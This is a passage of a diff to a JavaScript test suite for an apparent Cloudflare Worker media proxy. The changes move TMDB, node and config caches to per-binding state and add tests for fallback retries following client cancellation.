@@ -3672,11 +3822,11 @@ test("TMDB lookup cache stays bounded", async () => {
       const source = new URL(
         "https://worker.test/Items?AnyProviderIdEquals=tmdb.55&IncludeItemTypes=Movie",
       );
-      assert.ok(await convertTmdbRequestFromUrl(source, { TMDB_API_READ_TOKEN: "read-token" }));
+      assert.ok(await convertTmdbRequestFromUrl(source, tmdbEnv));
     },
   );
-  assert.equal(isolateState.TmdbLookupCache.size, 4096);
-  assert.equal(isolateState.TmdbLookupCache.has("seed:0"), false);
+  assert.equal(tmdbEnvState.TmdbLookupCache.size, 4096);
+  assert.equal(tmdbEnvState.TmdbLookupCache.has("seed:0"), false);
 });
 
 test("TMDB empty search results retry with the original title", async () => {
@@ -3816,6 +3966,157 @@ test("TMDB empty-result fallback never buffers a body over the size cap", async 
   );
 });
 
+test("TMDB fallback retry follows client cancellation", async () => {
+  const warnings = [];
+  const client = new AbortController();
+  const calls = [];
+  await withWorkerGlobals(
+    {
+      console: { ...console, warn: (...args) => warnings.push(args) },
+      fetch: async (url, init = {}) => {
+        calls.push({ url: String(url), aborted: init.signal?.aborted === true });
+        client.abort();
+        await new Promise((resolve) => setTimeout(resolve, 5));
+        if (init.signal?.aborted)
+          throw Object.assign(new Error("The operation was aborted"), { name: "AbortError" });
+        return new Response(JSON.stringify({ TotalRecordCount: 1, Items: [{ Name: "Hit" }] }), {
+          status: 200,
+          headers: { "Content-Type": "application/json" },
+        });
+      },
+    },
+    async () => {
+      const state = {
+        response: new Response(JSON.stringify({ TotalRecordCount: 0, Items: [] }), {
+          status: 200,
+          headers: { "Content-Type": "application/json" },
+        }),
+        finalUrl: new URL("https://origin.test/emby/Items?SearchTerm=x&IncludeItemTypes=Movie"),
+      };
+      const execution = {
+        tmdbConversion: { fallbackTitle: "Blade Runner" },
+        requestMethod: "GET",
+        upstreamTimeoutMs: 8000,
+        request: { signal: client.signal },
+      };
+      const next = await proxyService.applyTmdbEmptyResultFallback(execution, state, async () => ({
+        method: "GET",
+      }));
+      assert.equal(calls.length, 1);
+      assert.equal(calls[0].aborted, false);
+      // 客户端断开后这次兜底查询随之中止，回落到第一次的响应，而不是把迟到的结果交给客户端。
+      assert.equal(next, state);
+      assert.equal(execution.tmdbConversion.fallbackUsed, void 0);
+    },
+  );
+});
+
+test("TMDB fallback retry releases the upstream body it refuses", async () => {
+  let retryBodyCancelled = false;
+  await withWorkerGlobals(
+    {
+      fetch: async () =>
+        new Response(
+          new ReadableStream({
+            cancel() {
+              retryBodyCancelled = true;
+            },
+          }),
+          { status: 500, headers: { "Content-Type": "application/json" } },
+        ),
+    },
+    async () => {
+      const state = {
+        response: new Response(JSON.stringify({ TotalRecordCount: 0, Items: [] }), {
+          status: 200,
+          headers: { "Content-Type": "application/json" },
+        }),
+        finalUrl: new URL("https://origin.test/emby/Items?SearchTerm=x&IncludeItemTypes=Movie"),
+      };
+      const execution = {
+        tmdbConversion: { fallbackTitle: "Blade Runner" },
+        requestMethod: "GET",
+        upstreamTimeoutMs: 8000,
+      };
+      const next = await proxyService.applyTmdbEmptyResultFallback(execution, state, async () => ({
+        method: "GET",
+      }));
+      assert.equal(next, state);
+      assert.equal(
+        retryBodyCancelled,
+        true,
+        "a rejected fallback response must not keep its upstream body open",
+      );
+    },
+  );
+});
+
+test("TMDB fallback retry replaces releaseFetchController and stays bound to execution lifecycle", async () => {
+  const client = new AbortController();
+  const lifecycle = createProxyRequestLifecycle(client.signal);
+  let retrySignal = null;
+  let originalReleased = 0;
+  let originalBodyCancelled = 0;
+  await withWorkerGlobals(
+    {
+      fetch: async (_url, init = {}) => {
+        retrySignal = init.signal || null;
+        return new Response(JSON.stringify({ TotalRecordCount: 1, Items: [{ Name: "Hit" }] }), {
+          status: 200,
+          headers: { "Content-Type": "application/json" },
+        });
+      },
+    },
+    async () => {
+      const response = new Response(JSON.stringify({ TotalRecordCount: 0, Items: [] }), {
+        status: 200,
+        headers: { "Content-Type": "application/json" },
+      });
+      const originalClone = response.clone.bind(response);
+      response.clone = () => {
+        const cloned = originalClone();
+        const postCloneBody = response.body;
+        const originalCancel = postCloneBody.cancel.bind(postCloneBody);
+        postCloneBody.cancel = (...args) => {
+          originalBodyCancelled += 1;
+          return originalCancel(...args);
+        };
+        return cloned;
+      };
+      const state = {
+        response,
+        finalUrl: new URL("https://origin.test/emby/Items?SearchTerm=x&IncludeItemTypes=Movie"),
+        releaseFetchController() {
+          originalReleased += 1;
+        },
+      };
+      const execution = {
+        tmdbConversion: { fallbackTitle: "Blade Runner" },
+        requestMethod: "GET",
+        upstreamTimeoutMs: 8000,
+        request: { signal: client.signal },
+        requestLifecycle: lifecycle,
+      };
+      const next = await proxyService.applyTmdbEmptyResultFallback(execution, state, async () => ({
+        method: "GET",
+      }));
+      assert.equal(originalBodyCancelled, 1);
+      assert.equal(originalReleased, 1);
+      assert.notEqual(next.releaseFetchController, state.releaseFetchController);
+      assert.ok(retrySignal, "retry fetch must carry an abort signal");
+      assert.equal(retrySignal.aborted, false);
+      client.abort();
+      assert.equal(
+        retrySignal.aborted,
+        true,
+        "client abort after fallback selection must abort the retry fetch",
+      );
+      next.releaseFetchController();
+      lifecycle.dispose();
+    },
+  );
+});
+
 test("concurrent TMDB lookups for one id share a single request", async () => {
   isolateState.TmdbLookupCache.clear();
   let fetchCount = 0;
@@ -3846,7 +4147,9 @@ test("concurrent TMDB lookups for one id share a single request", async () => {
       for (let index = 0; index < 20; index += 1) await Promise.resolve();
       release();
       const converted = await Promise.all(pending);
-      assert.equal(fetchCount, 1, "同一个 id 的并发查询应合并成一次 TMDB 请求");
+      assert.equal(fetchCount, 3, "冷并发不跨请求共享 Promise，避免前请求结束导致 1101");
+      await convertTmdbRequestFromUrl(buildUrl(), credentials);
+      assert.equal(fetchCount, 3, "结果写入纯数据缓存后后续请求直接命中");
       for (const url of converted) {
         assert.equal(url.searchParams.get("SearchTerm"), "Blade Runner");
         assert.equal(url.searchParams.get("Years"), "1982");
@@ -3998,7 +4301,8 @@ test("TMDB provider id search does nothing without a configured credential", asy
 });
 
 test("TMDB provider id search memoizes a successful lookup", async () => {
-  isolateState.TmdbLookupCache.clear();
+  const tmdbEnv = { TMDB_API_READ_TOKEN: "read-token" };
+  getExecutionBindingCacheState(tmdbEnv).TmdbLookupCache.clear();
   let fetchCount = 0;
   await withWorkerGlobals(
     {
@@ -4013,8 +4317,8 @@ test("TMDB provider id search memoizes a successful lookup", async () => {
       const source = new URL(
         "https://worker.test/Items?AnyProviderIdEquals=tmdb.501&IncludeItemTypes=Movie",
       );
-      const first = await convertTmdbRequestFromUrl(source, { TMDB_API_READ_TOKEN: "read-token" });
-      const second = await convertTmdbRequestFromUrl(source, { TMDB_API_READ_TOKEN: "read-token" });
+      const first = await convertTmdbRequestFromUrl(source, tmdbEnv);
+      const second = await convertTmdbRequestFromUrl(source, tmdbEnv);
       assert.equal(first.searchParams.get("SearchTerm"), "Cached Movie");
       assert.equal(first.searchParams.get("Years"), "1999");
       assert.equal(second.searchParams.get("SearchTerm"), "Cached Movie");
@@ -4085,8 +4389,10 @@ test("TMDB provider id search treats config credentials as a group over env", as
 });
 
 test("TMDB lookup warns once when account-settings credentials shadow env credentials", async () => {
-  isolateState.TmdbLookupCache.clear();
-  isolateState.TmdbCredentialOverrideWarned = false;
+  const tmdbEnv = { TMDB_API_READ_TOKEN: "env-token" };
+  const tmdbEnvState = getExecutionBindingCacheState(tmdbEnv);
+  tmdbEnvState.TmdbLookupCache.clear();
+  tmdbEnvState.TmdbCredentialOverrideWarned = false;
   const warnings = [];
   let fetchCount = 0;
   await withWorkerGlobals(
@@ -4101,17 +4407,11 @@ test("TMDB lookup warns once when account-settings credentials shadow env creden
       const source = new URL(
         "https://worker.test/Items?AnyProviderIdEquals=tmdb.905&IncludeItemTypes=Movie",
       );
-      const converted = await convertTmdbRequestFromUrl(
-        source,
-        { TMDB_API_READ_TOKEN: "env-token" },
-        { tmdbApiV3Key: "config-v3-key" },
-      );
+      const converted = await convertTmdbRequestFromUrl(source, tmdbEnv, {
+        tmdbApiV3Key: "config-v3-key",
+      });
       assert.equal(converted.searchParams.get("SearchTerm"), "Shadowed");
-      await convertTmdbRequestFromUrl(
-        source,
-        { TMDB_API_READ_TOKEN: "env-token" },
-        { tmdbApiV3Key: "config-v3-key" },
-      );
+      await convertTmdbRequestFromUrl(source, tmdbEnv, { tmdbApiV3Key: "config-v3-key" });
     },
   );
   assert.equal(fetchCount, 1, "the repeated lookup must be served from cache");
@@ -4147,7 +4447,8 @@ test("TMDB provider id search falls back to env credentials when config is empty
 });
 
 test("TMDB provider id search short-caches a rejected lookup", async () => {
-  isolateState.TmdbLookupCache.clear();
+  const tmdbEnv = { TMDB_API_READ_TOKEN: "read-token" };
+  getExecutionBindingCacheState(tmdbEnv).TmdbLookupCache.clear();
   let fetchCount = 0;
   await withWorkerGlobals(
     {
@@ -4160,14 +4461,8 @@ test("TMDB provider id search short-caches a rejected lookup", async () => {
       const source = new URL(
         "https://worker.test/Items?AnyProviderIdEquals=tmdb.703&IncludeItemTypes=Movie",
       );
-      assert.equal(
-        await convertTmdbRequestFromUrl(source, { TMDB_API_READ_TOKEN: "read-token" }),
-        null,
-      );
-      assert.equal(
-        await convertTmdbRequestFromUrl(source, { TMDB_API_READ_TOKEN: "read-token" }),
-        null,
-      );
+      assert.equal(await convertTmdbRequestFromUrl(source, tmdbEnv), null);
+      assert.equal(await convertTmdbRequestFromUrl(source, tmdbEnv), null);
       assert.equal(fetchCount, 1);
     },
   );
@@ -4240,7 +4535,8 @@ test("TMDB provider id search skips episode and season lookups", async () => {
 });
 
 test("medb list counts replace the emos node /emby/Items/Counts response", async () => {
-  isolateState.MedbItemsCountsCache.clear();
+  const medbEnv = {};
+  getExecutionBindingCacheState(medbEnv).MedbItemsCountsCache.clear();
   const fetched = [];
   const counts = { movie: 12, series: 3, episode: 45, tv: 9 };
   const expectedCounts = { MovieCount: 12, SeriesCount: 3, EpisodeCount: 45 };
@@ -4259,7 +4555,7 @@ test("medb list counts replace the emos node /emby/Items/Counts response", async
     for (let attempt = 0; attempt < 2; attempt += 1) {
       const response = await serveMedbItemsCounts(
         new Request("https://worker.test/emos/emby/Items/Counts", { method: "GET" }),
-        {},
+        medbEnv,
         node,
         "emos",
         "/emby/Items/Counts",
@@ -4575,6 +4871,29 @@ test("protocol fallback keeps the retry fetch linked after the original is relea
   }
 });
 
+test("request lifecycle aborts every concurrently registered upstream fetch", () => {
+  const client = new AbortController();
+  const lifecycle = createProxyRequestLifecycle(client.signal);
+  const primary = new AbortController();
+  const retry = new AbortController();
+  const releasePrimary = lifecycle.setActiveFetchController(primary);
+  const releaseRetry = lifecycle.setActiveFetchController(retry);
+  client.abort();
+  assert.equal(lifecycle.getAbortReason(), "client_aborted");
+  // 单槽位登记时先注册的那次 fetch 会被摘掉 abort 关联；两次都在飞的请求都必须跟客户端取消走。
+  assert.equal(
+    primary.signal.aborted,
+    true,
+    "an overlapping fetch must follow client cancellation",
+  );
+  assert.equal(retry.signal.aborted, true);
+  releasePrimary();
+  releasePrimary();
+  releaseRetry();
+  assert.equal(lifecycle.isAborted(), true);
+  lifecycle.dispose();
+});
+
 test("failed protocol fallback surfaces the original response and records the retry outcome", async () => {
   const warnings = [];
   let retryBodyCancelled = false;
@@ -4825,6 +5144,66 @@ test("cross-target retry asks for the range without the client validator", async
   }
 });
 
+test("fetchUpstreamWithRetryLoop resolves lastFinalUrl lazily on error and passes finalUrlText on segment fast path", async () => {
+  const primaryTarget = createTargetRecord("https://origin-a.test");
+  const originalPerformUpstreamFetch = proxyService.performUpstreamFetch;
+  const originalPerformFetchWithTimeout = proxyService.performFetchWithTimeout;
+  const receivedOptions = [];
+  try {
+    proxyService.performFetchWithTimeout = async (finalUrl, _buildFetchOptions, options = {}) => {
+      receivedOptions.push({ finalUrl: finalUrl.toString(), finalUrlText: options.finalUrlText });
+      return {
+        response: new Response("ok", { status: 200 }),
+        finalUrl,
+        releaseFetchController() {},
+      };
+    };
+    const fastResult = await proxyService.performUpstreamFetch(
+      primaryTarget,
+      "/Videos/1/hls1/main/0.ts",
+      new URL("https://worker.test/alpha/Videos/1/hls1/main/0.ts?token=1"),
+      async () => ({ method: "GET" }),
+      { useFastSegmentBuilder: true },
+    );
+    assert.equal(fastResult.response.status, 200);
+    assert.equal(
+      receivedOptions[0].finalUrlText,
+      "https://origin-a.test/Videos/1/hls1/main/0.ts?token=1",
+    );
+    assert.equal(receivedOptions[0].finalUrl, receivedOptions[0].finalUrlText);
+
+    proxyService.performUpstreamFetch = async () => {
+      throw new Error("boom");
+    };
+    await assert.rejects(
+      proxyService.fetchUpstreamWithRetryLoop({
+        retryTargetRecords: [primaryTarget],
+        proxyPath: "/Videos/1/hls1/main/0.ts",
+        requestUrl: new URL("https://worker.test/alpha/Videos/1/hls1/main/0.ts?token=2"),
+        buildFetchOptions: async () => ({ method: "GET" }),
+        maxExtraAttempts: 0,
+        isRetry: false,
+        allowAutomaticRetry: false,
+        retryableStatuses: new Set([503]),
+        protocolFallback: false,
+        preparedBodyMode: "none",
+        segmentFastPathEnabled: true,
+        execution: { requestMethod: "GET", requestTraits: { isSegment: true } },
+      }),
+      (error) => {
+        assert.equal(
+          error.lastFinalUrl?.toString(),
+          "https://origin-a.test/Videos/1/hls1/main/0.ts?token=2",
+        );
+        return true;
+      },
+    );
+  } finally {
+    proxyService.performUpstreamFetch = originalPerformUpstreamFetch;
+    proxyService.performFetchWithTimeout = originalPerformFetchWithTimeout;
+  }
+});
+
 test("partial content never reaches a shared cache", () => {
   const request = new Request("https://worker.test/node/secret/Videos/1/Subtitles/2/Stream.srt", {
     headers: { Range: "bytes=0-511" },
@@ -4966,6 +5345,73 @@ test("entry direct range probe caches a non-redirecting upstream instead of re-p
     assert.equal(probeCount, 1, "a non-redirecting upstream must not be re-probed");
   } finally {
     proxyService.performFetchWithTimeout = originalPerformFetch;
+    isolateState.EntryDirectRangeProbeCache.clear();
+  }
+});
+
+test("concurrent entry-direct range probes share one HEAD", async () => {
+  isolateState.EntryDirectRangeProbeCache.clear();
+  const originalPerformFetch = proxyService.performFetchWithTimeout;
+  const originalRecordLog = proxyService.recordEntryDirectRangeProbeAccessLog;
+  let probeCount = 0;
+  let releaseProbe = () => {};
+  const probeGate = new Promise((resolve) => {
+    releaseProbe = resolve;
+  });
+  proxyService.performFetchWithTimeout = async () => {
+    probeCount += 1;
+    await probeGate;
+    return {
+      response: new Response(null, {
+        status: 302,
+        headers: { Location: "https://cdn.test/signed/stream?token=abc" },
+      }),
+      finalUrl: null,
+      releaseFetchController() {},
+    };
+  };
+  proxyService.recordEntryDirectRangeProbeAccessLog = () => {};
+  const buildExecution = () => ({
+    request: new Request("https://worker.test/node/secret/Videos/1/stream?api_key=k", {
+      headers: { Range: "bytes=0-1023" },
+    }),
+    requestMethod: "GET",
+    requestTraits: { isBigStream: true, rangeHeader: "bytes=0-1023" },
+    nodeName: "node-concurrent",
+    nodeKey: "secret",
+    nodeDerivedCacheRevision: "rev-1",
+    entryMode: "path",
+    linkVariant: "main",
+    dynamicCors: {},
+    finalOrigin: "*",
+    enableH3: false,
+    forceH1: false,
+    imageCacheMaxAge: 3600,
+    upstreamTimeoutMs: 8000,
+  });
+  try {
+    const pending = [0, 1, 2].map(() =>
+      proxyService.maybeProbeEntryDirectRangeRedirectResponse(
+        buildExecution(),
+        new URL("https://origin-a.test"),
+        () => ({ method: "HEAD" }),
+        { reason: "entry_direct_media" },
+      ),
+    );
+    releaseProbe();
+    const responses = await Promise.all(pending);
+    assert.equal(
+      probeCount,
+      3,
+      "cold concurrent probes run independently without cross-request promise sharing",
+    );
+    assert.deepEqual(
+      responses.map((response) => response?.status),
+      [302, 302, 302],
+    );
+  } finally {
+    proxyService.performFetchWithTimeout = originalPerformFetch;
+    proxyService.recordEntryDirectRangeProbeAccessLog = originalRecordLog;
     isolateState.EntryDirectRangeProbeCache.clear();
   }
 });
@@ -5298,7 +5744,7 @@ test("policy: Emby Web proxy blocks the exact subtree and up to 4 encoding layer
       },
     },
     async () => {
-      const request = new Request("https://worker.test/node/secret/Videos/1/stream?__pb_abs=1");
+      const request = new Request("https://worker.test/node/secret/Videos/1/stream");
       const response = await proxyService.handle(
         request,
         { target: "https://origin.test" },
@@ -5387,8 +5833,7 @@ test("policy: Emby Web proxy blocks the exact subtree and up to 4 encoding layer
   assert.equal(allowedRedirectFetchCount, 2);
 });
 
-test("runtime config refresh is single-flight and cached by namespace", async () => {
-  isolateState.SingleFlightTasks.clear();
+test("runtime config refresh runs independently per call and caches by namespace", async () => {
   invalidateRuntimeConfigCache();
   const loadGate = createDeferred();
   const loadStarted = createDeferred();
@@ -5411,21 +5856,19 @@ test("runtime config refresh is single-flight and cached by namespace", async ()
   const firstLoad = getRuntimeConfig(env);
   const secondLoad = getRuntimeConfig(env);
   await loadStarted.promise;
-  assert.equal(configReadCount, 1);
   loadGate.resolve();
 
   const [firstConfig, secondConfig] = await Promise.all([firstLoad, secondLoad]);
-  assert.equal(firstConfig, secondConfig);
   assert.equal(firstConfig.rateLimitRpm, 321);
-  assert.equal(await getRuntimeConfig(env), firstConfig);
-  assert.equal(configReadCount, 1);
+  assert.equal(secondConfig.rateLimitRpm, 321);
+  assert.equal(configReadCount, 2);
+  assert.equal(await getRuntimeConfig(env), secondConfig);
+  assert.equal(configReadCount, 2);
   assert.equal(configWriteCount, 0);
-  assert.equal(isolateState.SingleFlightTasks.size, 0);
   invalidateRuntimeConfigCache();
 });
 
 test("runtime config invalidation prevents an older load from restoring stale cache", async () => {
-  isolateState.SingleFlightTasks.clear();
   invalidateRuntimeConfigCache();
   const oldLoadGate = createDeferred();
   const oldLoadStarted = createDeferred();
@@ -5454,7 +5897,7 @@ test("runtime config invalidation prevents an older load from restoring stale ca
   oldLoadGate.resolve();
   const oldConfig = await oldLoad;
   assert.equal(oldConfig.rateLimitRpm, 100);
-  assert.equal(isolateState.ConfigCache.data.rateLimitRpm, 200);
+  assert.equal(getRuntimeConfigCacheState(env).ConfigCache.data.rateLimitRpm, 200);
   assert.equal(configReadCount, 2);
   invalidateRuntimeConfigCache();
 });
@@ -5515,13 +5958,12 @@ test("runtime config namespaces remain isolated within one KV binding", async ()
   invalidateRuntimeConfigCache();
 });
 
-test("KV mutation queues serialize one binding without blocking another", async () => {
+test("KV mutation runner does not block later requests behind an unsettled mutation", async () => {
   resetRuntimeBindingStates();
   const sharedBinding = {};
   const otherBinding = {};
   const firstStarted = createDeferred();
   const releaseFirst = createDeferred();
-  const otherStarted = createDeferred();
   const events = [];
 
   const first = runKvDataMutation(async () => {
@@ -5536,27 +5978,32 @@ test("KV mutation queues serialize one binding without blocking another", async 
   }, sharedBinding);
   const other = runKvDataMutation(async () => {
     events.push("other:start");
-    otherStarted.resolve();
     events.push("other:end");
   }, otherBinding);
 
-  await Promise.all([firstStarted.promise, otherStarted.promise]);
-  assert.deepEqual(events, ["first:start", "other:start", "other:end"]);
-  releaseFirst.resolve();
-  await Promise.all([first, second, other]);
+  await firstStarted.promise;
+  await Promise.all([second, other]);
   assert.deepEqual(events, [
     "first:start",
+    "second:start",
+    "second:end",
+    "other:start",
+    "other:end",
+  ]);
+  releaseFirst.resolve();
+  await first;
+  assert.deepEqual(events, [
+    "first:start",
+    "second:start",
+    "second:end",
     "other:start",
     "other:end",
     "first:end",
-    "second:start",
-    "second:end",
   ]);
   resetRuntimeBindingStates();
 });
 
 test("runtime config writes roll back when metadata persistence fails", async () => {
-  isolateState.SingleFlightTasks.clear();
   invalidateRuntimeConfigCache();
   const storedValues = new Map([[kernel.CONFIG_KEY, JSON.stringify({ rateLimitRpm: 10 })]]);
   let metadataFailurePending = true;
@@ -6707,8 +7154,7 @@ test("full import restores inherited host-prefix DNS after a node index rebuild 
   }
 });
 
-test("node revision refresh coalesces and hot node reads stay in memory", async () => {
-  isolateState.SingleFlightTasks.clear();
+test("node revision refresh runs independently and hot node reads stay in memory", async () => {
   isolateState.NodeCache.clear();
   invalidateNodesRevisionCache();
   const revisionGate = createDeferred();
@@ -6723,24 +7169,25 @@ test("node revision refresh coalesces and hot node reads stay in memory", async 
       return { revision: "nodes-r1" };
     },
   };
+  const nodeState = getNodeBindingCacheState(kv);
 
   const firstRevision = kernel.getNodesRevision(kv);
   const secondRevision = kernel.getNodesRevision(kv);
   await revisionReadStarted.promise;
-  assert.equal(revisionReadCount, 1);
   revisionGate.resolve();
   assert.deepEqual(await Promise.all([firstRevision, secondRevision]), ["nodes-r1", "nodes-r1"]);
+  assert.equal(revisionReadCount, 2);
 
-  isolateState.NodeCache.set("alpha", {
+  nodeState.NodeCache.set("alpha", {
     data: { target: "https://origin.test" },
     exp: Date.now() + 60000,
     nodesRevision: "nodes-r1",
   });
   const cachedNode = await kernel.getNode("alpha", { ENI_KV: kv }, null);
   assert.equal(cachedNode.target, "https://origin.test");
-  assert.equal(revisionReadCount, 1);
-  isolateState.NodeCache.clear();
-  invalidateNodesRevisionCache();
+  assert.equal(revisionReadCount, 2);
+  nodeState.NodeCache.clear();
+  invalidateNodesRevisionCache(kv);
 });
 
 test("nodes revision cache holds for its TTL instead of re-reading KV every second", async () => {
@@ -6757,7 +7204,6 @@ test("nodes revision cache holds for its TTL instead of re-reading KV every seco
     },
   };
   invalidateNodesRevisionCache(kv);
-  const state = getNodeBindingCacheState(kv);
   const realNow = Date.now;
   let clock = realNow();
   Date.now = () => clock;
@@ -6771,7 +7217,6 @@ test("nodes revision cache holds for its TTL instead of re-reading KV every seco
     assert.equal(reads, 2);
   } finally {
     Date.now = realNow;
-    state.SingleFlightTasks.clear();
     invalidateNodesRevisionCache(kv);
   }
 });
@@ -6843,7 +7288,6 @@ test("node resource limit checks stay per node record across oversized and norma
 });
 
 test("node revision read failures are retried instead of negative-cached", async () => {
-  isolateState.SingleFlightTasks.clear();
   invalidateNodesRevisionCache();
   let revisionReadCount = 0;
   const kv = {
@@ -6854,12 +7298,54 @@ test("node revision read failures are retried instead of negative-cached", async
       return { revision: "nodes-r2" };
     },
   };
+  const nodeState = getNodeBindingCacheState(kv);
 
   assert.equal(await kernel.getNodesRevision(kv), "");
-  assert.equal(isolateState.NodesRevisionCache, null);
+  assert.equal(nodeState.NodesRevisionCache, null);
   assert.equal(await kernel.getNodesRevision(kv), "nodes-r2");
   assert.equal(revisionReadCount, 2);
-  invalidateNodesRevisionCache();
+  invalidateNodesRevisionCache(kv);
+});
+
+test("getNode reads node record and nodes revision in parallel on cache miss", async () => {
+  const nodeGate = createDeferred();
+  const bothStarted = createDeferred();
+  const startedKeys = [];
+  const kv = {
+    async get(key) {
+      startedKeys.push(key);
+      if (
+        startedKeys.includes(`${kernel.PREFIX}parallel-alpha`) &&
+        startedKeys.includes(kernel.NODES_INDEX_META_KEY)
+      )
+        bothStarted.resolve();
+      if (key === `${kernel.PREFIX}parallel-alpha`) {
+        await nodeGate.promise;
+        return { target: "https://origin.test" };
+      }
+      if (key === kernel.NODES_INDEX_META_KEY) return { revision: "nodes-r9" };
+      return null;
+    },
+    async put() {},
+  };
+  invalidateNodesRevisionCache(kv);
+  const state = getNodeBindingCacheState(kv);
+  state.NodeCache.clear();
+  const pendingNode = kernel.getNode("parallel-alpha", { ENI_KV: kv }, { waitUntil() {} });
+  await Promise.race([
+    bothStarted.promise,
+    new Promise((_, reject) =>
+      setTimeout(() => reject(new Error("expected node and revision reads in parallel")), 500),
+    ),
+  ]);
+  assert.ok(startedKeys.includes(`${kernel.PREFIX}parallel-alpha`));
+  assert.ok(startedKeys.includes(kernel.NODES_INDEX_META_KEY));
+  nodeGate.resolve();
+  const loaded = await pendingNode;
+  assert.equal(loaded?.target, "https://origin.test:443");
+  assert.equal(state.NodeCache.get("parallel-alpha")?.nodesRevision, "nodes-r9");
+  state.NodeCache.clear();
+  invalidateNodesRevisionCache(kv);
 });
 
 test("node writes prevent older positive and negative reads from refilling memory", async () => {
@@ -6881,20 +7367,20 @@ test("node writes prevent older positive and negative reads from refilling memor
         throw new Error(`unexpected KV read: ${key}`);
       },
     };
+    const nodeState = getNodeBindingCacheState(kv);
 
     const staleRead = kernel.getNode(nodeName, { ENI_KV: kv }, null);
     await entityReadStarted.promise;
-    kernel.invalidateNodeCaches(nodeName, { invalidateList: true });
+    kernel.invalidateNodeCaches(nodeName, { kv, invalidateList: true });
     entityReadGate.resolve();
 
     assert.equal(await staleRead, null);
-    assert.equal(isolateState.NodeCache.has(nodeName), false);
+    assert.equal(nodeState.NodeCache.has(nodeName), false);
+    invalidateNodesRevisionCache(kv);
   }
-  invalidateNodesRevisionCache();
 });
 
 test("evicted node generations cannot revive an older cold read", async () => {
-  isolateState.SingleFlightTasks.clear();
   isolateState.NodeCache.clear();
   isolateState.NodeCacheGenerations.clear();
   const entityReadStarted = createDeferred();
@@ -6912,30 +7398,24 @@ test("evicted node generations cannot revive an older cold read", async () => {
   };
   const database = { ...kernel };
   database.upsertNodeSummaryEntry = async () => null;
+  const nodeState = getNodeBindingCacheState(kv);
 
   const staleRead = database.getNode("alpha", { ENI_KV: kv }, null);
   await entityReadStarted.promise;
-  database.invalidateNodeCaches([
-    "alpha",
-    ...Array.from({ length: 5000 }, (_, index) => `generation-churn-${index}`),
-  ]);
-  assert.equal(isolateState.NodeCacheGenerations.has("alpha"), false);
+  database.invalidateNodeCaches(
+    ["alpha", ...Array.from({ length: 5000 }, (_, index) => `generation-churn-${index}`)],
+    { kv },
+  );
+  assert.equal(nodeState.NodeCacheGenerations.has("alpha"), false);
   entityReadGate.resolve();
 
   assert.equal(await staleRead, null);
-  assert.equal(isolateState.NodeCache.has("alpha"), false);
-  isolateState.SingleFlightTasks.clear();
-  isolateState.NodeCache.clear();
-  isolateState.NodeCacheGenerations.clear();
+  assert.equal(nodeState.NodeCache.has("alpha"), false);
+  nodeState.NodeCache.clear();
+  nodeState.NodeCacheGenerations.clear();
 });
 
 test("unrelated node invalidation does not cancel another node's cold read", async () => {
-  isolateState.SingleFlightTasks.clear();
-  isolateState.NodeCache.clear();
-  isolateState.NodeCacheGenerations.clear();
-  isolateState.NodesListCache = null;
-  isolateState.NodesIndexCache = null;
-  invalidateNodesRevisionCache();
   const entityReadStarted = createDeferred();
   const entityReadGate = createDeferred();
   const kv = {
@@ -6950,23 +7430,24 @@ test("unrelated node invalidation does not cancel another node's cold read", asy
     },
     async put() {},
   };
+  const nodeState = getNodeBindingCacheState(kv);
   const nodeOperations = { ...kernel };
   Object.assign(nodeOperations, defineNodeRepositoryMethods({}, nodeOperations));
   nodeOperations.upsertNodeSummaryEntry = async () => null;
 
   const alphaRead = nodeOperations.getNode("alpha", { ENI_KV: kv }, null);
   await entityReadStarted.promise;
-  nodeOperations.invalidateNodeCaches("beta", { invalidateList: true });
+  nodeOperations.invalidateNodeCaches("beta", { kv, invalidateList: true });
   entityReadGate.resolve();
 
   const alphaNode = await alphaRead;
   assert.equal(new URL(alphaNode.target).hostname, "origin.test");
-  assert.equal(isolateState.NodeCache.get("alpha")?.data, alphaNode);
-  isolateState.NodeCache.clear();
-  isolateState.NodeCacheGenerations.clear();
-  isolateState.NodesListCache = null;
-  isolateState.NodesIndexCache = null;
-  invalidateNodesRevisionCache();
+  assert.equal(nodeState.NodeCache.get("alpha")?.data, alphaNode);
+  nodeState.NodeCache.clear();
+  nodeState.NodeCacheGenerations.clear();
+  nodeState.NodesListCache = null;
+  nodeState.NodesIndexCache = null;
+  invalidateNodesRevisionCache(kv);
 });
 
 test("stale node-summary reads cannot refill invalidated list caches", async () => {
@@ -6986,9 +7467,10 @@ test("stale node-summary reads cannot refill invalidated list caches", async () 
     },
   };
 
+  const nodeState = getNodeBindingCacheState(kv);
   const staleRead = kernel.getNodesSummaryIndex(kv, { useCache: false });
   await summaryReadStarted.promise;
-  invalidateNodesRevisionCache();
+  invalidateNodesRevisionCache(kv);
   summaryReadGate.resolve();
 
   const summaries = await staleRead;
@@ -6996,13 +7478,12 @@ test("stale node-summary reads cannot refill invalidated list caches", async () 
     summaries.map((node) => node.name),
     ["alpha"],
   );
-  assert.equal(isolateState.NodesListCache, null);
-  assert.equal(isolateState.NodesIndexCache, null);
-  invalidateNodesRevisionCache();
+  assert.equal(nodeState.NodesListCache, null);
+  assert.equal(nodeState.NodesIndexCache, null);
+  invalidateNodesRevisionCache(kv);
 });
 
-test("node-index mutations serialize so final KV and memory revisions match", async () => {
-  isolateState.NodeIndexMutationChain = Promise.resolve();
+test("node-index mutations do not block behind an unsettled prior write", async () => {
   isolateState.NodesListCache = null;
   isolateState.NodesIndexCache = null;
   invalidateNodesRevisionCache();
@@ -7034,30 +7515,20 @@ test("node-index mutations serialize so final KV and memory revisions match", as
 
   const oldMutation = database.persistNodesIndex(["old"], { kv });
   await oldWriteStarted.promise;
-  const freshMutation = database.persistNodesIndex(["fresh"], { kv });
-  assert.equal(putCount, 1);
+  await database.persistNodesIndex(["fresh"], { kv });
+  assert.equal(putCount, 3);
 
   oldWriteGate.resolve();
-  await Promise.all([oldMutation, freshMutation]);
+  await oldMutation;
 
-  assert.deepEqual(putKeys, [
-    kernel.NODES_INDEX_KEY,
-    kernel.NODES_INDEX_META_KEY,
-    kernel.NODES_INDEX_KEY,
-    kernel.NODES_INDEX_META_KEY,
-  ]);
-  assert.deepEqual(JSON.parse(storedValues.get(kernel.NODES_INDEX_KEY)), ["fresh"]);
-  const storedMeta = JSON.parse(storedValues.get(kernel.NODES_INDEX_META_KEY));
-  assert.equal(isolateState.NodesRevisionCache?.revision, storedMeta.revision);
-  assert.deepEqual(isolateState.NodesIndexCache?.data, ["fresh"]);
-  isolateState.NodeIndexMutationChain = Promise.resolve();
-  isolateState.NodesListCache = null;
